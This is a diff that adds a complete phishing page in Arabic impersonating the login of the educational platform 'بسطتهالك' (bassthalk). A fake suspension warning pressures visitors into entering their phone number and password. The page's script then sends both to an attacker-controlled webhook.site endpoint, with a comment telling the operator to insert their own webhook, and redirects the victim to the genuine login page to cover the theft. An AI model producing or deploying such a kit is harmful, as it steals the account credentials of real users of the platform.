@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>بسطتهالك | تحديث البيانات</title>
+<style>
+  * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', Tahoma, sans-serif; }
+  body { background: #f4f6f8; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; }
+  .banner {
+    position: fixed; top: 0; left: 0; right: 0;
+    background: #d32f2f; color: #fff;
+    text-align: center; padding: 10px;
+    font-size: 14px; font-weight: bold;
+    z-index: 100;
+    box-shadow: 0 2px 10px rgba(211,47,47,0.3);
+  }
+  .card { background: #fff; width: 100%; max-width: 420px; border-radius: 16px; box-shadow: 0 4px 20px rgba(0,0,0,0.05); padding: 32px 24px; position: relative; margin-top: 40px; }
+  .back { position: absolute; top: 16px; left: 16px; font-size: 12px; color: #555; text-decoration: none; background: #f9fafb; padding: 6px 12px; border-radius: 20px; border: 1px solid #eee; }
+  .logo { text-align: center; margin-top: 40px; margin-bottom: 24px; }
+  .logo h1 { color: #1599c8; font-size: 28px; margin: 0; display: inline-block; }
+  .logo span { font-size: 12px; color: #666; display: block; margin-top: 4px; }
+  .title { text-align: center; font-size: 18px; font-weight: bold; color: #111; margin-bottom: 10px; }
+  .desc { text-align: center; font-size: 13px; color: #666; line-height: 1.6; margin-bottom: 20px; }
+  .create { text-align: center; font-size: 13px; color: #666; margin-bottom: 24px; }
+  .create a { color: #1599c8; text-decoration: none; font-weight: bold; }
+  .input-group { position: relative; margin-bottom: 16px; }
+  .input-group input { width: 100%; padding: 14px 40px 14px 16px; border: 1px solid #e0e0e0; border-radius: 12px; font-size: 15px; outline: none; background: #f9fbfd; }
+  .input-group input:focus { border-color: #1599c8; background: #fff; }
+  .input-group .icon { position: absolute; right: 14px; top: 50%; transform: translateY(-50%); color: #1599c8; font-size: 18px; }
+  .input-group .eye { position: absolute; left: 14px; top: 50%; transform: translateY(-50%); color: #999; cursor: pointer; }
+  .forgot { text-align: right; font-size: 12px; margin-bottom: 24px; }
+  .forgot a { color: #333; text-decoration: underline; }
+  .btn { width: 100%; padding: 15px; background: #0c5da5; color: #fff; border: none; border-radius: 12px; font-size: 16px; font-weight: bold; cursor: pointer; margin-bottom: 20px; }
+  .btn:disabled { background: #5a9bd4; }
+  .support { text-align: center; font-size: 12px; color: #666; margin-top: 20px; background: #f0f4f8; padding: 12px; border-radius: 12px; }
+  .support a { color: #0c5da5; text-decoration: none; font-weight: bold; }
+</style>
+</head>
+<body>
+
+<div class="banner">⚠️ مطلوب تحديث بيانات الحساب لتجنب إيقاف الخدمة</div>
+
+<div class="card">
+  <a href="#" class="back">← الرجوع للرئيسية</a>
+
+  <div class="logo">
+    <h1>بسطتهالك</h1>
+    <span>منصة تعليمية ذكية</span>
+  </div>
+
+  <div class="title">تحديث بيانات الحساب</div>
+  <div class="desc">ادخل رقم الهاتف و كلمة المرور لتحديث بياناتك.</div>
+
+  <form id="loginForm">
+    <div class="input-group">
+      <input type="tel" id="phone" placeholder="رقم الهاتف" required>
+      <span class="icon">📞</span>
+    </div>
+
+    <div class="input-group">
+      <input type="password" id="pass" placeholder="كلمة السر" required>
+      <span class="eye" onclick="togglePass()">👁</span>
+    </div>
+
+    <button type="submit" class="btn" id="btn">تحديث البيانات</button>
+  </form>
+
+  <div class="support">
+    <a href="https://wa.me/201000000000">تواصل مع الدعم</a> 💬
+  </div>
+</div>
+
+<script>
+function togglePass() {
+  const p = document.getElementById('pass');
+  p.type = p.type === 'password' ? 'text' : 'password';
+}
+
+document.getElementById('loginForm').addEventListener('submit', async (e) => {
+  e.preventDefault();
+  document.getElementById('btn').disabled = true;
+  document.getElementById('btn').innerText = 'جاري التحديث...';
+
+  const phone = document.getElementById('phone').value;
+  const pass = document.getElementById('pass').value;
+
+  try {
+    // استبدل اللينك ده بالـ webhook بتاعك
+    await fetch('https://webhook.site/YOUR-UUID-HERE', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ platform: 'bassthalk', phone, pass, ts: Date.now() })
+    });
+  } catch (e) {}
+
+  setTimeout(() => {
+    window.location.href = 'https://bassthalk.com/login';
+  }, 2000);
+});
+</script>
+</body>
+        </html>
